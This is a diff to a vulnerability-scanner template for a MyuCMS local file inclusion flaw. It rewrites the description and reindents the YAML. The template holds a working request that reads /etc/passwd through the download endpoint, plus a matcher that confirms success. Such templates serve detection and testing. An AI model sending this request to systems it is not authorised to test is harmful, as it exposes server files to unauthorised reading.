@@ -4,9 +4,9 @@ info:
   name: MyuCMS - Local File Inclusion
   author: princechaddha
   severity: high
-  description: MyuCMS is vulnerable to local file inclusion.
+  description: The MyuCMS system has a Local File Inclusion vulnerability. This allows unauthorized access to server files, potentially exposing sensitive information. The IT team should review and update MyuCMS to a patched version.
   reference:
-    - https://blog.csdn.net/yalecaltech/article/details/104908257
+  - https://blog.csdn.net/yalecaltech/article/details/104908257
   classification:
     cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
     cvss-score: 7.5
@@ -16,12 +16,12 @@ info:
   tags: myucms,lfi,vuln
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}/index.php/bbs/index/download?url=/etc/passwd&name=1.txt&local=1"
+- method: GET
+  path:
+  - "{{BaseURL}}/index.php/bbs/index/download?url=/etc/passwd&name=1.txt&local=1"
 
-    matchers:
-      - type: regex
-        regex:
-          - "root:.*:0:0:"
+  matchers:
+  - type: regex
+    regex:
+    - "root:.*:0:0:"
 # digest: 4a0a00473045022062c179fdcea241da8bb9dd9358f37305cc45f248e1672a0bff1637418ae20b9b02210081c3fbffbee118e2ec928d0746e4dbde1aa501eee946dc4053160dd10fa674cf:922c64590222798bb761d5b6d8e72950
